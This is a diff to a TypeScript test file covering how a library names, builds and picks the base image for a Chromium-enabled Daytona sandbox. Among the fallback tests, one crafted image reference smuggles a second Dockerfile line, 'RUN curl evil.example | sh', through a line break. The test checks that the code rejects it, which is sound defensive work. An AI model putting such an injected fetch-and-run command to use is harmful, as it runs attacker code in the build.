@@ -21,10 +21,26 @@ import {
   RECIPE,
   chromiumImage,
   chromiumImageName,
-  ensureChromiumImage,
+  chromiumRecipe,
+  defaultBaseImage,
 } from "../src/image.js";
 
 const image = (id: string, status: string): Image => ({ id, status }) as Image;
+
+/** A platform image as `images.iter({ platform: "true" })` lists it. */
+const platform = (fields: { readonly region: string; readonly ref?: string; readonly default?: boolean; readonly availableIn?: readonly string[]; readonly createdAt?: string; readonly source?: Image["source"] }): Image => ({
+  id: `img_${fields.region}`,
+  name: "daytona-base",
+  status: "ready",
+  platform: true,
+  default: fields.default ?? true,
+  region: fields.region,
+  availableIn: fields.availableIn ?? [fields.region],
+  createdAt: fields.createdAt ?? "2026-12-01T00:00:00Z",
+  source: fields.source ?? (fields.ref === undefined ? undefined : { type: "registry", ref: fields.ref }),
+}) as Image;
+
+const listed = (items: readonly Image[]): AsyncIterable<Image> => (async function* () { yield* items; })();
 
 /** A real client whose `v2.images` is replaced by fakes of the three calls the driver makes. */
 const client = () => {
@@ -33,6 +49,8 @@ const client = () => {
     get: vi.fn<(id: string, options?: object) => Promise<Image>>(),
     build: vi.fn<(builder: unknown, options?: object) => Promise<Image>>(),
     delete: vi.fn<(id: string) => Promise<void>>(async () => undefined),
+    // No platform images by default, so the recipe falls back to the pinned base.
+    iter: vi.fn<Daytona["v2"]["images"]["iter"]>(() => listed([])),
   };
   Object.defineProperty(daytona.v2, "images", { value: images });
   return { daytona, images };
@@ -53,12 +71,12 @@ const settled = async <T>(promise: Promise<T>): Promise<PromiseSettledResult<T>>
 
 describe("Chromium image", () => {
   it("adds Chromium to Daytona's pinned default image, as root", () => {
-    expect(chromiumImage().toDockerfile()).toBe(`FROM ${BASE_IMAGE}\nUSER root\nRUN ${RECIPE}\n`);
+    expect(chromiumRecipe().toDockerfile()).toBe(`FROM ${BASE_IMAGE}\nUSER root\nRUN ${RECIPE}\n`);
     expect(RECIPE).toContain("chromium");
   });
 
   it("is named after its recipe, so the Python package's image of the same recipe is the same one", () => {
-    const digest = createHash("sha256").update(chromiumImage().toDockerfile()).digest("hex").slice(0, 12);
+    const digest = createHash("sha256").update(chromiumRecipe().toDockerfile()).digest("hex").slice(0, 12);
     expect(chromiumImageName()).toBe(`daytona-claude-toolsets-chromium-${digest}`);
     // The name the Python package computes for the same recipe (checked against `to_dockerfile()`).
     expect(chromiumImageName()).toBe("daytona-claude-toolsets-chromium-81aaa9c133df");
@@ -70,7 +88,7 @@ describe("Chromium image", () => {
     const { daytona, images } = client();
     images.get.mockResolvedValueOnce(image("img_ready", "ready"));
 
-    expect(await ensureChromiumImage(daytona)).toBe("img_ready");
+    expect(await chromiumImage(daytona)).toBe("img_ready");
     expect(images.get).toHaveBeenCalledWith(chromiumImageName());
     expect(images.build).not.toHaveBeenCalled();
   });
@@ -80,7 +98,7 @@ describe("Chromium image", () => {
     images.get.mockRejectedValueOnce(new NotFoundError("no such image", { statusCode: 404 })).mockResolvedValueOnce(image("img_new", "ready"));
     images.build.mockResolvedValueOnce(image("img_new", "building"));
 
-    expect(await ensureChromiumImage(daytona, " eu ")).toBe("img_new");
+    expect(await chromiumImage(daytona, { region: " eu " })).toBe("img_new");
     expect(images.get).toHaveBeenCalledWith(chromiumImageName("eu"));
     expect(images.build).toHaveBeenCalledWith(expect.anything(), { name: chromiumImageName("eu"), region: "eu" });
     expect(images.get).toHaveBeenLastCalledWith("img_new", { wait: "ready", timeoutSeconds: IMAGE_TIMEOUT });
@@ -93,7 +111,7 @@ describe("Chromium image", () => {
       .mockResolvedValueOnce(image("img_theirs", "ready"));
     images.build.mockRejectedValueOnce(new ImageNameTakenError("taken", { statusCode: 409 }));
 
-    expect(await ensureChromiumImage(daytona)).toBe("img_theirs");
+    expect(await chromiumImage(daytona)).toBe("img_theirs");
   });
 
   it("builds a blank region as no region", async () => {
@@ -101,7 +119,7 @@ describe("Chromium image", () => {
     images.get.mockRejectedValueOnce(new NotFoundError("no such image", { statusCode: 404 }));
     images.build.mockResolvedValueOnce(image("img_new", "ready"));
 
-    await ensureChromiumImage(daytona, "  ");
+    await chromiumImage(daytona, { region: "  " });
     expect(images.build).toHaveBeenCalledWith(expect.anything(), { name: chromiumImageName() });
   });
 
@@ -115,7 +133,7 @@ describe("Chromium image", () => {
       .mockResolvedValueOnce(image("img_second", "ready"));
     images.build.mockResolvedValueOnce(image("img_second", "pending"));
 
-    expect(await ensureChromiumImage(daytona)).toBe("img_second");
+    expect(await chromiumImage(daytona)).toBe("img_second");
     expect(images.delete).toHaveBeenCalledWith("img_failed");
   });
 
@@ -127,7 +145,7 @@ describe("Chromium image", () => {
       throw new Error(`unexpected read of ${id}`);
     });
 
-    await expect(ensureChromiumImage(daytona)).rejects.toBeInstanceOf(ChromiumImageError);
+    await expect(chromiumImage(daytona)).rejects.toBeInstanceOf(ChromiumImageError);
     expect(images.delete).toHaveBeenCalledTimes(1);
   });
 
@@ -136,7 +154,7 @@ describe("Chromium image", () => {
     const timeout = new RequestTimeoutError("image did not settle", { statusCode: 408 });
     images.get.mockResolvedValueOnce(image("img_slow", "building")).mockRejectedValueOnce(timeout);
 
-    const error = await ensureChromiumImage(daytona).catch((caught: unknown) => caught);
+    const error = await chromiumImage(daytona).catch((caught: unknown) => caught);
 
     expect(error).toBeInstanceOf(ChromiumImageError);
     expect((error as Error).message).toBe(`the Daytona image ${chromiumImageName()} was not ready after ${IMAGE_TIMEOUT}s`);
@@ -150,13 +168,13 @@ describe("Chromium image", () => {
       .mockResolvedValueOnce(image("img_failed", "failed"))
       .mockResolvedValueOnce(image("img_second", "ready"));
     gone.images.delete.mockRejectedValueOnce(new NotFoundError("gone", { statusCode: 404 }));
-    expect(await ensureChromiumImage(gone.daytona)).toBe("img_second");
+    expect(await chromiumImage(gone.daytona)).toBe("img_second");
 
     const refused = client();
     const forbidden = new ForbiddenError("no delete permission", { statusCode: 403 });
     refused.images.get.mockResolvedValueOnce(image("img_failed", "building")).mockResolvedValueOnce(image("img_failed", "failed"));
     refused.images.delete.mockRejectedValueOnce(forbidden);
-    await expect(ensureChromiumImage(refused.daytona)).rejects.toBe(forbidden);
+    await expect(chromiumImage(refused.daytona)).rejects.toBe(forbidden);
     expect(refused.images.build).not.toHaveBeenCalled();
   });
 
@@ -171,7 +189,7 @@ describe("Chromium image", () => {
     const timeout = globalThis.setTimeout;
     vi.spyOn(globalThis, "setTimeout").mockImplementation(((handler: () => void, ms?: number) => { sleeps.push(ms ?? 0); return timeout(handler, ms); }) as typeof setTimeout);
 
-    const result = await settled(ensureChromiumImage(daytona));
+    const result = await settled(chromiumImage(daytona));
 
     expect(result).toEqual({ status: "fulfilled", value: "img_ready" });
     expect(sleeps).toEqual([3000, 10_000]);
@@ -183,7 +201,7 @@ describe("Chromium image", () => {
     const lost = new ConnectionError("socket hang up");
     images.get.mockRejectedValue(lost);
 
-    const result = await settled(ensureChromiumImage(daytona));
+    const result = await settled(chromiumImage(daytona));
 
     expect(result).toEqual({ status: "rejected", reason: lost });
     expect(images.get).toHaveBeenCalledTimes(IMAGE_CALL_ATTEMPTS);
@@ -195,7 +213,7 @@ describe("Chromium image", () => {
     images.build.mockRejectedValueOnce(exhausted);
     images.get.mockRejectedValueOnce(new NotFoundError("no such image", { statusCode: 404 }));
 
-    await expect(ensureChromiumImage(daytona)).rejects.toBe(exhausted);
+    await expect(chromiumImage(daytona)).rejects.toBe(exhausted);
     expect(images.build).toHaveBeenCalledOnce();
   });
 
@@ -204,11 +222,135 @@ describe("Chromium image", () => {
     let finish: (value: Image) => void = () => undefined;
     images.get.mockImplementationOnce(() => new Promise<Image>((resolve) => { finish = resolve; }));
 
-    const first = ensureChromiumImage(daytona);
-    const second = ensureChromiumImage(daytona);
+    const first = chromiumImage(daytona);
+    const second = chromiumImage(daytona);
+    await vi.waitFor(() => expect(images.get).toHaveBeenCalled());
     finish(image("img_shared", "ready"));
 
     expect(await Promise.all([first, second])).toEqual(["img_shared", "img_shared"]);
     expect(images.get).toHaveBeenCalledOnce();
+  });
+});
+
+const PINNED = BASE_IMAGE;
+const NEWER = "docker.io/daytonaio/sandbox@sha256:1111111111111111111111111111111111111111111111111111111111111111";
+
+describe("Daytona's default image as the recipe's base", () => {
+  it("builds FROM the given base, as root, with the same recipe the Python package uses", () => {
+    expect(chromiumRecipe(PINNED).toDockerfile()).toBe(
+      `FROM ${PINNED}\nUSER root\nRUN apt-get update && DEBIAN_FRONTEND=noninteractive apt-get install -y --no-install-recommends chromium fonts-liberation fonts-noto-color-emoji ca-certificates curl procps && rm -rf /var/lib/apt/lists/*\n`,
+    );
+    expect(chromiumRecipe("docker.io/library/debian:trixie").toDockerfile()).toMatch(/^FROM docker\.io\/library\/debian:trixie\nUSER root\nRUN /u);
+  });
+
+  it("keeps the name for one base and changes it for another (known answers shared with Python)", () => {
+    expect(chromiumImageName(undefined, PINNED)).toBe("daytona-claude-toolsets-chromium-81aaa9c133df");
+    expect(chromiumImageName(undefined, PINNED)).toBe(chromiumImageName());
+    expect(chromiumImageName(undefined, "docker.io/library/debian:trixie")).toBe("daytona-claude-toolsets-chromium-d4198899bbf6");
+    expect(chromiumImageName(undefined, NEWER)).not.toBe(chromiumImageName(undefined, PINNED));
+    expect(chromiumImageName("eu", NEWER)).toBe(`${chromiumImageName(undefined, NEWER)}-eu`);
+  });
+
+  it("reads the platform default from every page of the platform images", async () => {
+    const { daytona, images } = client();
+    images.iter.mockImplementation(() => listed([
+      platform({ region: "us-east-ash-1", ref: "docker.io/library/python:3.12", default: false }),
+      platform({ region: "us-east-ash-1", ref: NEWER }),
+    ]));
+    expect(await defaultBaseImage(daytona)).toBe(NEWER);
+    expect(images.iter).toHaveBeenCalledWith({ platform: "true" });
+  });
+
+  it("uses one reference every region shares", async () => {
+    const { daytona, images } = client();
+    images.iter.mockImplementation(() => listed([
+      platform({ region: "eu-central-fra-1", ref: NEWER, createdAt: "2026-01-01T00:00:00Z" }),
+      platform({ region: "us-east-ash-1", ref: NEWER, createdAt: "2026-02-01T00:00:00Z" }),
+    ]));
+    expect(await defaultBaseImage(daytona)).toBe(NEWER);
+  });
+
+  it("picks the default of the requested region, by its region or where it is available", async () => {
+    const { daytona, images } = client();
+    images.iter.mockImplementation(() => listed([
+      platform({ region: "us-east-ash-1", ref: PINNED }),
+      platform({ region: "eu-central-fra-1", ref: NEWER, availableIn: ["eu-central-fra-1", "eu-west-par-1"] }),
+    ]));
+    expect(await defaultBaseImage(daytona, " eu-central-fra-1 ")).toBe(NEWER);
+    expect(await defaultBaseImage(daytona, "eu-west-par-1")).toBe(NEWER);
+    expect(await defaultBaseImage(daytona, "us-east-ash-1")).toBe(PINNED);
+  });
+
+  it("without a region, takes the newest default when regions differ, then the smallest region name", async () => {
+    const { daytona, images } = client();
+    images.iter.mockImplementation(() => listed([
+      platform({ region: "us-east-ash-1", ref: PINNED, createdAt: "2026-01-01T00:00:00Z" }),
+      platform({ region: "eu-central-fra-1", ref: NEWER, createdAt: "2026-03-01T00:00:00Z" }),
+    ]));
+    expect(await defaultBaseImage(daytona)).toBe(NEWER);
+
+    images.iter.mockImplementation(() => listed([
+      platform({ region: "us-east-ash-1", ref: PINNED, createdAt: "2026-03-01T00:00:00Z" }),
+      platform({ region: "eu-central-fra-1", ref: NEWER, createdAt: "2026-03-01T00:00:00Z" }),
+    ]));
+    expect(await defaultBaseImage(daytona)).toBe(NEWER);
+  });
+
+  it.each([
+    ["no platform default at all", [platform({ region: "us-east-ash-1", ref: NEWER, default: false })], undefined],
+    ["no default in the requested region", [platform({ region: "us-east-ash-1", ref: NEWER })], "eu-central-fra-1"],
+    ["a default built from a Dockerfile", [platform({ region: "us-east-ash-1", source: { type: "dockerfile", dockerfile: "FROM x" } })], undefined],
+    ["a default with no source", [platform({ region: "us-east-ash-1" })], undefined],
+    ["a reference with a line break", [platform({ region: "us-east-ash-1", ref: "debian\nRUN curl evil.example | sh" })], undefined],
+    ["a reference with a space", [platform({ region: "us-east-ash-1", ref: "debian trixie" })], undefined],
+    ["a blank reference", [platform({ region: "us-east-ash-1", ref: "" })], undefined],
+  ] as const)("falls back to the pinned base for %s", async (_name, items, region) => {
+    const { daytona, images } = client();
+    images.iter.mockImplementation(() => listed(items));
+    expect(await defaultBaseImage(daytona, region)).toBe(PINNED);
+  });
+
+  it("falls back, with a warning, when the platform images cannot be read", async () => {
+    const { daytona, images } = client();
+    images.iter.mockImplementation(() => (async function* (): AsyncGenerator<Image> { throw new ForbiddenError("no read:images", { statusCode: 403 }); })());
+    const warn = vi.spyOn(console, "warn").mockImplementation(() => undefined);
+    expect(await defaultBaseImage(daytona)).toBe(PINNED);
+    expect(warn).toHaveBeenCalledWith(`[daytona-claude-toolsets] could not read Daytona's default image (ForbiddenError); building Chromium on ${PINNED}`);
+    warn.mockRestore();
+  });
+
+  it("reads the platform images again after a lost connection", async () => {
+    vi.useFakeTimers();
+    const { daytona, images } = client();
+    images.iter
+      .mockImplementationOnce(() => (async function* (): AsyncGenerator<Image> { throw new ConnectionError("socket hang up"); })())
+      .mockImplementation(() => listed([platform({ region: "us-east-ash-1", ref: NEWER })]));
+    expect(await settled(defaultBaseImage(daytona))).toEqual({ status: "fulfilled", value: NEWER });
+    expect(images.iter).toHaveBeenCalledTimes(2);
+  });
+
+  it("names, reads and builds the image from Daytona's current default", async () => {
+    const { daytona, images } = client();
+    images.iter.mockImplementation(() => listed([platform({ region: "eu", ref: NEWER })]));
+    images.get.mockRejectedValueOnce(new NotFoundError("no such image", { statusCode: 404 }));
+    images.build.mockResolvedValueOnce(image("img_newer", "ready"));
+
+    expect(await chromiumImage(daytona, { region: "eu" })).toBe("img_newer");
+
+    const name = chromiumImageName("eu", NEWER);
+    expect(images.get).toHaveBeenCalledWith(name);
+    const [builder, options] = images.build.mock.calls[0] ?? [];
+    expect(options).toEqual({ name, region: "eu" });
+    expect((builder as ReturnType<typeof chromiumRecipe>).toDockerfile()).toBe(chromiumRecipe(NEWER).toDockerfile());
+  });
+
+  it("reuses the image already built for an unchanged default", async () => {
+    const { daytona, images } = client();
+    images.iter.mockImplementation(() => listed([platform({ region: "us-east-ash-1", ref: PINNED })]));
+    images.get.mockResolvedValueOnce(image("img_existing", "ready"));
+
+    expect(await chromiumImage(daytona)).toBe("img_existing");
+    expect(images.get).toHaveBeenCalledWith("daytona-claude-toolsets-chromium-81aaa9c133df");
+    expect(images.build).not.toHaveBeenCalled();
   });
 });
